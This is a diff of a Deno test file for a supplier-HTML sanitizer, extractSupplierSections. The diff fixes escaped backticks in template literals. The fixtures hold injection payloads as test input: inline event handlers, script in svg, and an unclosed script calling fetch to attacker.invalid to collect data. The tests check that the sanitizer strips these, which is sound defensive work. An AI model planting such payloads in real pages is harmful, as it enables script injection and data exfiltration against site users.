@@ -294,7 +294,7 @@ Deno.test("rejects Shopify storefront shell accidentally stored as product body 
 
 
 Deno.test("extracts product accordions inside nested product__accordion wrappers", () => {
-  const html = \`
+  const html = `
     <div class="product__accordion">
       <details>
         <summary>Product Details</summary>
@@ -305,7 +305,7 @@ Deno.test("extracts product accordions inside nested product__accordion wrappers
       </details>
     </div>
     <div class="footer-accordion"><details><summary>Shipping</summary><p>Footer only.</p></details></div>
-  \`;
+  `;
   const result = extractSupplierSections(html);
   assert(result !== null);
   assertStringIncludes(result, "Magnesium Complex");
@@ -314,7 +314,7 @@ Deno.test("extracts product accordions inside nested product__accordion wrappers
 });
 
 Deno.test("removes active content and strips all supplier-controlled attributes", () => {
-  const html = \`
+  const html = `
     <button aria-controls="details">Product Details</button>
     <div id="details">
       <h3 onclick="alert(1)">Vitamin D3</h3>
@@ -326,7 +326,7 @@ Deno.test("removes active content and strips all supplier-controlled attributes"
       <svg onload="alert(4)"><script>alert(5)</script></svg>
       <style>body{display:none}</style>
     </div>
-  \`;
+  `;
   const result = extractSupplierSections(html);
   assert(result !== null);
   assertStringIncludes(result, "Vitamin D3");
@@ -337,14 +337,14 @@ Deno.test("removes active content and strips all supplier-controlled attributes"
 });
 
 Deno.test("keeps safe product text before malformed unclosed script and discards the script tail", () => {
-  const html = \`
+  const html = `
     <button aria-controls="details">Product Details</button>
     <div id="details">
       <h3>Omega 3 Fish Oil</h3>
       <p>Each serving provides essential omega three fatty acids for everyday nutritional support.</p>
       <script>window.__injected = true; fetch("https://attacker.invalid/collect");
     </div>
-  \`;
+  `;
   const result = extractSupplierSections(html);
   assert(result !== null);
   assertStringIncludes(result, "Omega 3 Fish Oil");
@@ -353,11 +353,11 @@ Deno.test("keeps safe product text before malformed unclosed script and discards
 });
 
 Deno.test("decodes decimal and hexadecimal HTML entities in supplier product text", () => {
-  const html = \`
+  const html = `
     <button aria-controls="details">Product Details</button>
     <div id="details"><p>Vitamin C &#49;000 mg &amp; zinc &#x3C; daily serving details &#x3E;.</p>
       <p>This product description contains enough useful information for the customer.</p></div>
-  \`;
+  `;
   const result = extractSupplierSections(html);
   assert(result !== null);
   assertStringIncludes(result, "Vitamin C 1000 mg & zinc < daily serving details >.");
